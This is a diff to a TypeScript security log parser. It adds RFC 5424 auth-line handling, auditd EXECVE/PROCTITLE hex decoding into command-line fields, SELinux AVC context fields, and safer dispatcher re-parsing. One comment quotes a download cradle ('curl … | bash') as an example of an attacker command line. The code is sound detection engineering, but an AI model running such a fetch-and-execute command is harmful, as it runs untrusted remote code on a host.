@@ -307,6 +307,10 @@ const _RFC3164_MONTHS: Record<string, number> = {
   Jan: 0, Feb: 1, Mar: 2, Apr: 3, May: 4, Jun: 5,
   Jul: 6, Aug: 7, Sep: 8, Oct: 9, Nov: 10, Dec: 11,
 };
+// The inverse, for rebuilding an RFC3164-shaped stamp when a 5424 line has to
+// be handed to a parser whose regex anchors on the 3164 date form.
+const _MONTH_ABBR = ["Jan", "Feb", "Mar", "Apr", "May", "Jun",
+                     "Jul", "Aug", "Sep", "Oct", "Nov", "Dec"];
 const _SYSLOG_TZ_OFFSET_MIN = (() => {
   const v = parseInt(process.env.SYSLOG_TZ_OFFSET_MINUTES ?? "0", 10);
   return Number.isFinite(v) && Math.abs(v) <= 14 * 60 ? v : 0;
@@ -949,6 +953,41 @@ function parseSyslog5424(line: string): NormalizedLog | null {
   // storing the dash (which downstream gates can't reason about).
   const app  = m[5] !== "-" ? m[5] : undefined;
   const host = m[4] !== "-" ? m[4] : undefined;
+
+  // parseSyslog3164 has an AUTH_PROGRAM_RE hand-off to parseAuthLog (F-006);
+  // this parser had none, and the dispatcher's inner re-parse cannot rescue it
+  // because the bare body ("Failed password for root from …") carries no syslog
+  // framing for parseAuthLog's regex to anchor on — it returns raw, which the
+  // dispatch branch rejects. RFC 5424 is what rsyslog emits under
+  // RSYSLOG_SyslogProtocol23Format and what syslog-ng's syslog() driver emits,
+  // i.e. the standard for TLS/relay forwarding, so on those hosts every SSH
+  // brute force, every successful root login and every sudo landed as
+  // category "syslog" with user and action NULL — a failed root login was
+  // field-identical to a successful publickey login. Reconstruct the 3164
+  // shape parseAuthLog anchors on and keep the auth fields.
+  if (app && AUTH_PROGRAM_RE.test(app)) {
+    const d = tsValid ? parsedTs : new Date();
+    const stamp = `${_MONTH_ABBR[d.getUTCMonth()]} ${String(d.getUTCDate()).padStart(2, " ")} `
+      + `${String(d.getUTCHours()).padStart(2, "0")}:${String(d.getUTCMinutes()).padStart(2, "0")}:`
+      + `${String(d.getUTCSeconds()).padStart(2, "0")}`;
+    const pid = m[6] !== "-" ? `[${m[6]}]` : "";
+    const auth = parseAuthLog(`${stamp} ${host || "-"} ${app}${pid}: ${m[8] || ""}`);
+    if (auth) {
+      return {
+        ...auth,
+        // The 5424 timestamp is full-precision and zone-qualified; the
+        // reconstructed year-less stamp above exists only to satisfy the
+        // regex, so never let it become the event time.
+        timestamp: tsValid ? parsedTs : new Date(),
+        source: app || host || "syslog",
+        hostname: host,
+        application: app,
+        rawLine: line,
+        parserUsed: "syslog5424_auth",
+      };
+    }
+  }
+
   return {
     timestamp: tsValid ? parsedTs : new Date(),
     source: app || host || "syslog",
@@ -1148,10 +1187,38 @@ function parseAuthLog(line: string): NormalizedLog | null {
 //    type=SYSCALL msg=audit(1679900000.123:456): arch=... syscall=... ...
 // ══════════════════════════════════════════════════════════════════════════════
 
+// auditd hex-encodes any EXECVE argument or PROCTITLE that contains a space,
+// quote or NUL — which is precisely the shape an attacker's command line has.
+// Decoding it is what turns `a1=2D6C61` back into `-la`.
+function _auditHexDecode(v: string): string | undefined {
+  if (!/^(?:[0-9A-Fa-f]{2}){2,}$/.test(v)) return undefined;
+  let out = "";
+  for (let i = 0; i < v.length; i += 2) {
+    const c = parseInt(v.slice(i, i + 2), 16);
+    // NUL separates PROCTITLE arguments; anything below space that isn't a
+    // separator means this was a number, not hex-encoded text.
+    if (c === 0) { out += " "; continue; }
+    if (c < 0x20 || c > 0x7e) return undefined;
+    out += String.fromCharCode(c);
+  }
+  return out;
+}
+
 function parseAuditd(line: string): NormalizedLog | null {
   const typeMatch = line.match(/type=(\S+)/);
   const auditMatch = line.match(/msg=audit\((\d+\.\d+):\d+\)/);
   if (!typeMatch) return null;
+  // Native /var/log/audit/audit.log AVC records start `type=AVC msg=audit(`, so
+  // this parser — dispatch step 10 — claimed 100% of them and parseSELinuxAVC,
+  // step 230, was structurally unreachable for the primary SELinux source. An
+  // AVC record has no op=, and isExec is false, so action came out undefined:
+  // `action=deny` rules never matched an SELinux denial, a granted AVC was
+  // stamped "warn" identically to a denial, and comm= plus the scontext/tcontext
+  // pair — the two fields every AVC rule keys on — were dropped. The `node=`
+  // prefixed variant (remote audispd forwarding) escaped this gate and reached
+  // the right parser, so the same event normalized two incompatible ways
+  // depending only on transport. Decline it here; the specialist handles it.
+  if (/^AVC$/i.test(typeMatch[1]) && /avc:\s+(?:denied|granted)/i.test(line)) return null;
 
   const fields: Record<string, string> = {};
   const kvRe = /(\w+)=(?:"([^"]*)"|(\S+))/g;
@@ -1169,9 +1236,35 @@ function parseAuditd(line: string): NormalizedLog | null {
   // res=; syscall/exec records convey the action via the executable.
   const op = line.match(/\bop=([^\s']+)/)?.[1];
   const res = fields.res?.replace(/'+$/, "");
+
+  // EXECVE is the record that carries the argv, and it was parsed into the local
+  // `fields` map and then emitted in NO structured field at all — the executed
+  // command line is the single highest-value field in Linux process telemetry.
+  // Worse, the post-parse extractor's user-agent fallback matches any trailing
+  // quoted token containing curl/wget/python, so a download cradle
+  // (`curl -s http://…/x.sh | bash`) was filed into fields.userAgent: the
+  // command-line rules found nothing AND the UA baselines were poisoned with
+  // shell commands. Reconstruct argv in index order, decoding auditd's hex form.
+  const argvParts: string[] = [];
+  {
+    const argRe = /\ba(\d{1,3})=(?:"([^"]*)"|(\S+))/g;
+    let am: RegExpExecArray | null;
+    while ((am = argRe.exec(line)) !== null) {
+      const idx = parseInt(am[1], 10);
+      const val = am[2] !== undefined ? am[2] : (_auditHexDecode(am[3]) ?? am[3]);
+      argvParts[idx] = val;
+    }
+  }
+  const argv = argvParts.filter((v) => v !== undefined);
+  // PROCTITLE carries the whole cmdline hex-encoded with NUL separators.
+  const proctitle = fields.proctitle ? _auditHexDecode(fields.proctitle) : undefined;
+  const commandLine = (argv.length ? argv.join(" ") : proctitle?.trim()) || undefined;
+  const processName = argv[0] ?? fields.exe ?? proctitle?.trim().split(/\s+/)[0];
+
   const action = op
     ? (res ? `${op}:${res}` : op)
-    : isExec && fields.exe ? `exec:${fields.exe}` : undefined;
+    : isExec && fields.exe ? `exec:${fields.exe}`
+    : isExec && processName ? `exec:${processName}` : undefined;
   // NOTE: auditSuccess is computed below and folded into level/message; the action
   // string keeps the op:res shape callers already match on.
 
@@ -1214,6 +1307,14 @@ function parseAuditd(line: string): NormalizedLog | null {
     sourceIp: safeIp(auditAddr || auditHost),
     hostname: auditHost,
     action,
+    // Populating `fields` here also stops the post-parse extractor from running
+    // on this line at all, which is what filed the command line as a user agent.
+    fields: (commandLine || processName || auditKey) ? {
+      ...(commandLine ? { commandLine: commandLine.slice(0, 500) } : {}),
+      ...(processName ? { processName: processName.slice(0, 300) } : {}),
+      ...(auditKey ? { auditRuleKey: auditKey } : {}),
+      ...(auditSuccess ? { outcome: auditFailed ? "failure" : "success" } : {}),
+    } : undefined,
     rawLine: line,
     parserUsed: "auditd",
   };
@@ -42447,13 +42548,39 @@ function parseSELinuxAVC(line: string): NormalizedLog | null {
   const perm = line.match(/\{\s+([^}]+)\s+\}/)?.[1]?.trim();
   const ts = line.match(/audit\((\d+)\.\d+:\d+\)/)?.[1];
   const isDenied = /denied/i.test(action || "");
+  // The confining domain and the target type are the two fields every SELinux
+  // denial rule keys on ("httpd_t reading shadow_t"), and neither was emitted —
+  // nor was the object class, nor whether the policy was actually enforcing.
+  // Without them the message named the process but not what it was denied
+  // access TO, so an httpd escape and a routine label mismatch read alike.
+  const scontext = line.match(/\bscontext=(\S+)/)?.[1];
+  const tcontext = line.match(/\btcontext=(\S+)/)?.[1];
+  const tclass = line.match(/\btclass=(\S+)/)?.[1];
+  const name = line.match(/\bname="([^"]+)"/)?.[1];
+  const permissive = line.match(/\bpermissive=(\d)/)?.[1];
   return {
     timestamp: ts ? new Date(parseInt(ts) * 1000) : new Date(),
     source: "selinux",
     level: isDenied ? "warn" : "info",
     category: "system",
-    message: `[SELinux AVC] ${action || "denied"} { ${perm || ""} } comm="${comm || ""}" path="${path || ""}" pid=${pid || ""}`,
+    message: [`[SELinux AVC] ${action || "denied"} { ${perm || ""} } comm="${comm || ""}"`,
+              path ? `path="${path}"` : name ? `name="${name}"` : "",
+              `pid=${pid || ""}`,
+              scontext ? `scontext=${scontext}` : "",
+              tcontext ? `tcontext=${tcontext}` : "",
+              tclass ? `tclass=${tclass}` : "",
+              // permissive=1 means the policy LOGGED the denial but allowed it —
+              // the opposite operational meaning of an enforced denial.
+              permissive === "1" ? "permissive=1 (not enforced)" : ""].filter(Boolean).join(" "),
     action: isDenied ? "deny" : "allow",
+    fields: {
+      ...(comm ? { processName: comm } : {}),
+      ...(path || name ? { filePath: (path || name)!.slice(0, 400) } : {}),
+      ...(scontext ? { sourceContext: scontext } : {}),
+      ...(tcontext ? { targetContext: tcontext } : {}),
+      ...(tclass ? { targetClass: tclass } : {}),
+      outcome: isDenied ? "failure" : "success",
+    },
     rawLine: line,
     parserUsed: "selinux-avc",
   };
@@ -91500,7 +91627,10 @@ function parseLogLineInternal(line: string, tenantId?: string, sourceKey?: strin
       // handler. Re-run the dispatcher on the extracted inner message —
       // if a specific parser matches, prefer its result; otherwise keep
       // the generic envelope so we still record SOMETHING.
-      const inner = (parsed as any).message?.trim();
+      // As in the 3164 branch below: only a GENERIC envelope may be overridden.
+      // parseSyslog5424 now hands auth-daemon lines to parseAuthLog and returns
+      // "syslog5424_auth", a finished parse that a k=v scrape must not displace.
+      const inner = parsed.parserUsed === "syslog5424" ? (parsed as any).message?.trim() : null;
       if (inner && inner !== trimmed && inner.length > 8) {
         const specific = _parseInner(inner, tenantId);
         if (specific && specific.parserUsed !== "raw" && specific.parserUsed !== "syslog5424") {
@@ -91572,11 +91702,22 @@ function parseLogLineInternal(line: string, tenantId?: string, sourceKey?: strin
       if (innerMsg) candidates.push(innerMsg);
       if (envelopeStripped && envelopeStripped !== innerMsg) candidates.push(envelopeStripped);
 
-      for (const cand of candidates) {
-        if (cand.length <= 8) continue;
-        const specific = _parseInner(cand, tenantId);
-        if (specific && specific.parserUsed !== "raw" && specific.parserUsed !== "syslog3164") {
-          return { ...specific, timestamp: specific.timestamp ?? parsed.timestamp, rawLine: line };
+      // Only a GENERIC envelope may be overridden. parseSyslog3164 already hands
+      // auth-daemon lines to parseAuthLog and returns "syslog3164_auth" — a
+      // finished, specialised parse. Letting the inner re-parse win there threw it
+      // away: a sudo body is nothing but k=v pairs, so kv-generic always claimed
+      // it, and every forwarded privilege escalation arrived as category
+      // "general" with user NULL and action NULL. sshd survived (its message has
+      // no k=v), which is exactly what made the gap invisible to spot checks —
+      // sudo rules saw zero events from every host forwarding auth.log over
+      // syslog, the normal enterprise deployment, while working on local files.
+      if (parsed.parserUsed === "syslog3164") {
+        for (const cand of candidates) {
+          if (cand.length <= 8) continue;
+          const specific = _parseInner(cand, tenantId);
+          if (specific && specific.parserUsed !== "raw" && specific.parserUsed !== "syslog3164") {
+            return { ...specific, timestamp: specific.timestamp ?? parsed.timestamp, rawLine: line };
+          }
         }
       }
       return parsed;
